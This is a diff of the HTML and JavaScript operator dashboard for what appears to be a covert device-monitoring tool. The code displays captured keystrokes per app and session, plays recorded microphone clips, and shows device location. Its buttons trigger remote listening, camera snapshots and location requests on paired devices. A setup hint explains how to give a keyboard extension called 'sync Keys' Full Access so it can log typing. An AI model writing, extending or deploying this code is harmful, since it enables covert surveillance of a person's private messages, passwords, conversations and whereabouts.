-hhmm=function(t){var d=new Date(t);return isNaN(d)?'--':d.toLocaleString('en-US',{timeZone:TZONE,year:'numeric',month:'short',day:'numeric',hour:'numeric',minute:'2-digit',hour12:true});};
-setWhere=function(text,d){
-lastWhereText=String(text==null?'':text);
-lastWhereDev=d||'';
-renderWhere();
-};
-function startWhereTicker(){ if(whereTicker!==null) return; whereTicker=setInterval(renderWhere,1000); }
-function stopWhereTicker(){ if(whereTicker!==null){ clearInterval(whereTicker); whereTicker=null; } }
-if (typeof document!=='undefined' && document.addEventListener) {
-  document.addEventListener('visibilitychange', function(){ if(document.hidden) stopWhereTicker(); else { renderWhere(); startWhereTicker(); } });
-  if (!document.hidden) startWhereTicker();
-}
-renderWhere();
-})();
-</script>
-<script>
-(function(){
-window.onerror=function(m,s,l){
-showErrorStrip('JS ERROR: '+m+(l?' line '+l:''));
-addLog('JS ERROR: '+m+' @'+l);
-setStatus('JS ERROR: '+m+' line '+l);
-};
-window.addEventListener('unhandledrejection',function(e){
-var reason=e&&e.reason;
-var msg=(reason&&(reason.message||reason.stack))||reason||'unhandled rejection';
-showErrorStrip('PROMISE: '+String(msg));
-addLog('PROMISE: '+String(msg));
+$('clips').addEventListener('click', function (e) {
+  var b = e.target.closest('.playClip'); if (!b) return;
+  var c = state.clips[Number(b.dataset.i)]; if (!c) return;
+  try { var audio = new Audio(relayBase() + (c.url || ('/clips/' + encodeURIComponent(c.name) + '?t=' + state.token))); audio.play(); } catch (err) {}
 });
-var updPrev=window.__upd;
-window.__upd=function(s){
-if(s&&s.indexOf('console: ')===0)addLog(s);
-else if(s){ addLog(updateLogText(s)); setStatus(s); }
-if(updPrev)updPrev(s);
-};
-})();
-</script>
-<style id="tgtfix">#tgt:disabled{opacity:.35}#tgtwrap.dim{opacity:.5}</style>
-<script>
-(function(){
-var tgt=document.getElementById('tgt');
-var devSel=document.getElementById('devSel');
-function sync(){
-var off=state.sel==='*';
-tgt.disabled=off;
-if(off)tgt.checked=false;
-tgt.parentNode.classList.toggle('dim',off);
-tgt.parentNode.title=off?'pick a device to target it':'send only to '+state.sel;
-}
-var rdPrev=renderDevs;
-renderDevs=function(){rdPrev();sync();};
-devSel.addEventListener('change',sync);
-sync();
-})();
-</script>
-<script>
-document.addEventListener('click', function (e) {
-  var el = e.target.closest ? e.target.closest('.alert') : null;
-  if (!el) return;
-  var a = el.__alert;
-  if (!a) { setStatus('alert has no data'); return; }
-  showDetail(a);
+$('overClose').onclick = function () { $('overlay').classList.remove('on'); };
+$('overlay').onclick = function (e) { if (e.target === $('overlay')) $('overlay').classList.remove('on'); };
+$('listenBtn').onclick = function () { send({ id: 'ui-listen-' + Date.now(), type: 'cmd', cmd: 'listen', seconds: 300 }); };
+$('stopBtn').onclick = function () { send({ id: 'ui-stop-' + Date.now(), type: 'cmd', cmd: 'stopListen' }); };
+$('snapBtn').onclick = function () { send({ id: 'ui-snap-' + Date.now(), type: 'cmd', cmd: 'snap' }); };
+$('frontBtn').onclick = function () { send({ id: 'ui-front-' + Date.now(), type: 'cmd', cmd: 'front' }); };
+$('locateBtn').onclick = function () { send({ id: 'ui-locate-' + Date.now(), type: 'cmd', cmd: 'locate' }); };
+Promise.all([idbGet('keys'), idbGet('alerts'), idbGet('clips'), idbGet('loc')]).then(function (vals) {
+  if (Array.isArray(vals[0])) { vals[0].forEach(function (k) { state.keyIds.add(k.id); }); state.keys = vals[0]; }
+  if (Array.isArray(vals[1])) state.alerts = vals[1];
+  if (Array.isArray(vals[2])) state.clips = vals[2];
+  if (vals[3]) state.loc = vals[3];
+  renderKeylog(); renderAlerts(); renderClips(); renderLive();
 });
-document.addEventListener('keydown', function (e) {
-  if (e.key !== 'Enter' && e.key !== ' ') return;
-  var el = e.target && e.target.classList && e.target.classList.contains('alert') ? e.target : null;
-  if (!el) return;
-  e.preventDefault();
-  if (typeof el.click === 'function') el.click();
-});
-</script>
-<script>
-(function(){
-  var box = document.createElement('div'); box.id = 'filesbox';
-  var pane = document.createElement('section'); pane.className = 'pane'; pane.id = 'pane-files';
-  pane.append(box); document.getElementById('pane').append(pane);
-  var tab = document.createElement('button'); tab.className = 'tab'; tab.dataset.p = 'files'; tab.textContent = 'Files'; tab.setAttribute('role','tab'); tab.setAttribute('aria-selected','false'); tab.setAttribute('aria-controls','pane-files');
-  tab.onclick = function(){ window.showPane('files'); };
-  document.getElementById('tabs').append(tab);
-  window.loadFiles = function(){
-    box.textContent = 'loading...';
-    fetch('/files?t=' + encodeURIComponent(TOK)).then(function(r){ return r.json(); }).then(function(j){
-      box.textContent = '';
-      if (!j.files || !j.files.length) { box.textContent = 'no files'; return; }
-      j.files.forEach(function(f){
-        var row = document.createElement('div'); row.className = 'cliprow';
-        var a = document.createElement('audio'); a.controls = true; a.preload = 'none';
-        a.src = '/clips/' + encodeURIComponent(f.name) + '?t=' + encodeURIComponent(TOK);
-        a.style.cssText = 'flex:1;height:32px';
-        var dl = document.createElement('a'); dl.href = a.src; dl.download = f.name; dl.textContent = '\u2193';
-        dl.style.cssText = 'padding:0 6px;text-decoration:none';
-        row.append(a, dl); box.append(row);
-      });
-    }).catch(function(e){ box.textContent = 'fetch failed: ' + e.message; });
-  };
-})();
-</script>
-<script>
-(function(){
-  var base = location.protocol === 'file:' ? 'http://127.0.0.1:8080' : '';
-  var pane = document.createElement('section'); pane.className = 'pane'; pane.id = 'pane-pair';
-  var box = document.createElement('div'); box.id = 'pairbox';
-  var img = document.createElement('img'); img.alt = 'pairing QR'; img.style.cssText = 'width:min(320px,90vw);height:auto;background:#fff;border-radius:12px;display:block;margin:10px auto';
-  img.src = base + '/pair/qr.png?t=' + encodeURIComponent(TOK);
-  var info = document.createElement('div'); info.className = 'status'; info.style.textAlign = 'left'; info.textContent = 'loading pairing...';
-  box.append(img, info); pane.append(box); document.getElementById('pane').append(pane);
-  var tab = document.createElement('button'); tab.className = 'tab'; tab.dataset.p = 'pair'; tab.textContent = 'Pair'; tab.setAttribute('role','tab'); tab.setAttribute('aria-selected','false'); tab.setAttribute('aria-controls','pane-pair');
-  tab.onclick = function(){ window.showPane('pair'); };
-  document.getElementById('tabs').append(tab);
-  document.getElementById('pairBtn').onclick = function(){ window.showPane('pair'); };
-  fetch(base + '/pair?t=' + encodeURIComponent(TOK)).then(function(r){ return r.json(); }).then(function(j){
-    info.textContent = 'SAS ' + j.sas + '\n' + j.url + '\nrelay ' + j.host + ':' + j.port + (j.tls ? ' TLS' : ' no-TLS (Tailscale-only v1)');
-  }).catch(function(e){ info.textContent = 'pairing failed: ' + e.message; });
-})();
-</script>
-<script>
-(function(){
-  // Bottom tab bar: Map, Timeline, Keylog, Media, Settings.
-  var style = document.createElement('style');
-  style.textContent = '#tabs .tab{display:none}#tabs .tab[data-p="live"],#tabs .tab[data-p="alerts"],#tabs .tab[data-p="keylog"],#tabs .tab[data-p="clips"],#tabs .tab[data-p="config"]{display:block}#tabs{padding-bottom:calc(4px + env(safe-area-inset-bottom));padding-left:calc(4px + env(safe-area-inset-left));padding-right:calc(4px + env(safe-area-inset-right));}#pane-keylog.on{display:flex;flex-direction:column}#keyControls{position:sticky;top:0;z-index:2;background:#0b0f17;padding:6px 0;display:flex;gap:6px;flex-wrap:wrap}#keyList{display:flex;flex-direction:column;gap:8px}.kentry{background:#131a22;border-radius:8px;padding:8px;overflow:visible;max-height:none}.khead{display:flex;gap:8px;align-items:center;flex-wrap:wrap;font-size:10px;opacity:.75;font-family:ui-monospace,monospace}.ktext{display:block;overflow:visible;max-height:none;white-space:pre-wrap;overflow-wrap:anywhere;word-break:break-word;font-family:-apple-system, "Apple Color Emoji", "Segoe UI Emoji", "Noto Color Emoji", ui-monospace, monospace;font-size:12px;line-height:1.45;margin-top:6px}.kentry button{margin-left:auto;width:auto;padding:2px 7px;font-size:10px}#keySummary{cursor:pointer;margin-top:6px}';
-  document.head.appendChild(style);
-  var labels = { live: 'Map', alerts: 'Timeline', keylog: 'Keylog', clips: 'Media', config: 'Settings' };
-  var tabsEl = document.getElementById('tabs');
-  Array.prototype.forEach.call(tabsEl.querySelectorAll('.tab'), function(b){ var k=b.dataset.p; if (labels[k]) b.textContent = labels[k]; });
-  var pane = document.getElementById('pane-keylog');
-  pane.innerHTML = '';
-  var controls = document.createElement('div'); controls.id = 'keyControls';
-  var search = document.createElement('input'); search.id = 'keySearch'; search.placeholder = 'search keylog...'; search.style.flex = '1';
-  var appSel = document.createElement('select'); appSel.id = 'keyApp'; appSel.style.width = 'auto';
-  var kindSel = document.createElement('select'); kindSel.id = 'keyKind'; kindSel.style.width = 'auto';
-  var kindKey = document.createElement('option'); kindKey.value = 'key'; kindKey.textContent = 'keys'; kindSel.appendChild(kindKey);
-  var kindAll = document.createElement('option'); kindAll.value = '*'; kindAll.textContent = 'all events'; kindSel.appendChild(kindAll);
-  kindSel.value = 'key';
-  controls.append(search, appSel, kindSel);
-  var list = document.createElement('div'); list.id = 'keyList';
-  var countEl = document.createElement('div'); countEl.className = 'status'; countEl.style.textAlign = 'left';
-  var keyHealth = document.createElement('div'); keyHealth.id = 'keylogHealth'; keyHealth.className = 'status'; keyHealth.style.textAlign = 'left';
-  keyHealth.textContent = keylogHealthText(null);
-  pane.append(controls, keyHealth, countEl, list);
-  function refreshKeyHealth() {
-    fetch((location.protocol === 'file:' ? 'http://127.0.0.1:8080' : '') + '/health' + (TOK ? '?t=' + encodeURIComponent(TOK) : ''))
-      .then(function (r) { return r.json(); })
-      .then(function (j) {
-        if (j && j.health && j.health.keylog === 'extension not in this build') keyHealth.textContent = 'extension not in this build';
-        else if (j && j.keylog) keyHealth.textContent = keylogHealthText(j.keylog);
-        var sn = document.getElementById('screenTimeNote');
-        if (sn && j && j.health && j.health.screenTime) sn.textContent = j.health.screenTime;
-      })
-      .catch(function () {});
-  }
-  refreshKeyHealth();
-  setInterval(refreshKeyHealth, 5000);
-  var shown = 200;
-  var summary = document.createElement('div'); summary.id = 'keySummary'; summary.className = 'alert'; summary.style.fontSize = '12px'; summary.setAttribute('role','button'); summary.tabIndex = 0;
-  var hdr = document.getElementById('hdr') || document.body;
-  hdr.appendChild(summary);
-  summary.onclick = function(){ if (window.showPane) window.showPane('keylog'); else { var t=document.querySelector('#tabs .tab[data-p="keylog"]'); if(t)t.click(); } };
-window.trim = function(){
-if(state.log.length>20000){
-var removed=state.log.splice(0,state.log.length-20000);
-for(var i=0;i<removed.length;i++){
-var r=removed[i];
-if(r&&r.key)delete logKeys[r.key];
-}
-}
-if(state.alerts.length>5000)state.alerts.length=5000;
-if(state.clips.length>2000)state.clips.length=2000;
-};
-  function entries() {
-    var out = keylogSort(state.log);
-    var q = (search.value || '').toLowerCase();
-    var app = appSel.value || '*';
-    var kind = kindSel.value || 'key';
-    return out.filter(function(e){
-      var txt = String(e && e.text || '');
-      if (q && txt.toLowerCase().indexOf(q) < 0) return false;
-      var a = String(e && (e.app || e.bundle) || '-');
-      if (app !== '*' && a !== app) return false;
-      var k = String(e && e.kind || 'event');
-      if (kind === 'key') { if (k !== 'key') return false; }
-      else if (kind !== '*' && k !== kind) return false;
-      return true;
-    });
-  }
-  function refreshApps() {
-    var cur = appSel.value || '*';
-    var apps = {};
-    state.log.forEach(function(e){ var a=String(e && (e.app || e.bundle) || '-'); apps[a]=1; });
-    appSel.textContent = '';
-    var all = document.createElement('option'); all.value='*'; all.textContent='all apps'; appSel.appendChild(all);
-    Object.keys(apps).sort().forEach(function(a){ var o=document.createElement('option'); o.value=a; o.textContent=a; appSel.appendChild(o); });
-    appSel.value = apps[cur] ? cur : '*';
-  }
-  function entryKey(e) {
-    return String(e && (e.id || e.key || (String(e.t || '') + '|' + String(e.text || ''))) || '');
-  }
-  function updateSummary() {
-    var newest = keylogSort(state.log)[0] || null;
-    summary.textContent = 'Keylog: ' + state.log.filter(function(e){ return String(e && e.kind || 'event') === 'key'; }).length + ' keys' + (newest ? ' · newest ' + keylogNewestLine(newest) : '');
-  }
-  function entryNode(e) {
-    var row = document.createElement('div'); row.className = 'kentry';
-    row.dataset.k = entryKey(e);
-    var head = document.createElement('div'); head.className = 'khead';
-    var ts = document.createElement('span'); ts.textContent = hhmm(e.t);
-    var app = document.createElement('span'); app.textContent = 'app: ' + (e.app || e.bundle || '-');
-    var sess = document.createElement('span'); sess.textContent = 'session: ' + (e.session || '-');
-    var copy = document.createElement('button'); copy.textContent = 'Copy'; copy.onclick = function(ev){ ev.stopPropagation(); try { navigator.clipboard.writeText(String(e.text || '')); setStatus('keylog entry copied'); } catch (err) { setStatus('copy failed'); } };
-    head.append(ts, app, sess, copy);
-    var body = document.createElement('div'); body.className = 'ktext'; body.textContent = displayKeylogText(e.text);
-    row.append(head, body);
-    return row;
-  }
-  function appendPage() {
-    var rows = entries();
-    var end = Math.min(rows.length, shown);
-    for (var i = list.childElementCount; i < end; i++) list.appendChild(entryNode(rows[i]));
-    countEl.textContent = rows.length + ' entries' + (rows.length > shown ? (' · showing ' + Math.min(shown, rows.length)) : '');
-  }
-  function render(reset) {
-    refreshApps();
-    if (reset !== false) { shown = 200; list.textContent = ''; }
-    if (!state.log.length) {
-      var empty = document.createElement('div'); empty.className = 'status'; empty.style.textAlign = 'left'; empty.textContent = 'No keylog entries yet — likely accessibility permission off or keyboard Full Access is not enabled (Settings > General > Keyboard > Keyboards > sync Keys > Allow Full Access).';
-      list.appendChild(empty); countEl.textContent = '0 entries';
-    } else {
-      appendPage();
-    }
-    updateSummary();
-    summary.title = 'Open Keylog tab';
-    lastFilter = filterSig();
-    var sc = document.getElementById('pane'); lastScroll = sc ? sc.scrollTop : 0;
-  }
-  function filterSig() {
-    return String(search.value || '') + '\u0001' + String(appSel.value || '*') + '\u0001' + String(kindSel.value || 'key');
-  }
-  var lastFilter = null, lastScroll = null;
-  renderLog = function(){
-    var before = filterSig();
-    if (before !== lastFilter) { render(true); return; }
-    var sc = document.getElementById('pane');
-    var scroll = sc ? sc.scrollTop : 0;
-    if (scroll !== lastScroll) { render(true); return; }
-    refreshApps();
-    if (filterSig() !== lastFilter) { render(true); return; }
-    var rows = entries();
-    var existing = [];
-    for (var i = 0; i < list.children.length; i++) {
-      var ck = list.children[i].dataset ? list.children[i].dataset.k : '';
-      if (ck) existing.push(ck);
-    }
-    var newRows = keylogNewHeadRows(existing, rows);
-    var newSet = Object.create(null);
-    newRows.forEach(function (e) { newSet[entryKey(e)] = 1; });
-    var seenOld = false, allHead = true;
-    for (var j = 0; j < rows.length; j++) {
-      if (newSet[entryKey(rows[j])]) { if (seenOld) { allHead = false; break; } }
-      else seenOld = true;
-    }
-    if (!allHead || !newRows.length) {
-      if (!allHead) { render(true); return; }
-      updateSummary();
-      var rowsLen = rows.length;
-      countEl.textContent = rowsLen + ' entries' + (rowsLen > shown ? (' · showing ' + Math.min(shown, rowsLen)) : '');
-      lastScroll = scroll;
-      return;
-    }
-    if (list.firstChild && !(list.firstChild.dataset && list.firstChild.dataset.k)) list.textContent = '';
-    var frag = document.createDocumentFragment();
-    newRows.forEach(function (e) { frag.appendChild(entryNode(e)); });
-    if (list.firstChild) list.insertBefore(frag, list.firstChild); else list.appendChild(frag);
-    while (list.childElementCount > shown) list.removeChild(list.lastChild);
-    updateSummary();
-    countEl.textContent = rows.length + ' entries' + (rows.length > shown ? (' · showing ' + Math.min(shown, rows.length)) : '');
-    lastScroll = scroll;
-  };
-  search.addEventListener('input', function(){ render(true); });
-  appSel.addEventListener('change', function(){ render(true); });
-  kindSel.addEventListener('change', function(){ render(true); });
-  var scroller = document.getElementById('pane');
-  scroller.addEventListener('scroll', function(){ if (!pane.classList.contains('on')) return; if (scroller.scrollTop + scroller.clientHeight >= scroller.scrollHeight - 120) { shown += 200; appendPage(); } }, {passive:true});
-  if (window.showPane && (location.hash || '').slice(1) === 'keylog') window.showPane('keylog');
-  render(true);
-})();
+connectWS();
+pollHealth();
+setInterval(pollHealth, 5000);
+setInterval(renderDoctor, 5000);
 </script>
 </body>
 </html>
-
